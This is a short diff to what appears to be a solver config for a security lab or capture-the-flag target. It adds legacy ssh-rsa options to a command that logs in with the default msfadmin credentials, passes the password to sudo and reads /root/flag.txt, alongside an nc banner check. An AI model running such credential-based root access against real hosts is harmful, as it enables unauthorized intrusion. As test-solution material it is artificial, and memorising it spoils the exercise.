@@ -21,7 +21,7 @@ solver:
     command: nc -w 5 {target.target} 22 </dev/null | head -1
     expect: SSH
   - name: Root flag is readable only with elevated privileges
-    command: sshpass -p msfadmin ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null msfadmin@{target.target} 'echo msfadmin | sudo -S cat /root/flag.txt' 2>&1 | tr -d '\r'
+    command: sshpass -p msfadmin ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o HostKeyAlgorithms=+ssh-rsa -o PubkeyAcceptedAlgorithms=+ssh-rsa msfadmin@{target.target} 'echo msfadmin | sudo -S cat /root/flag.txt' 2>&1 | tr -d '\r'
     expect: '{flag}'
 expected_flag_count: 1
 expected_flag: '{flag}'
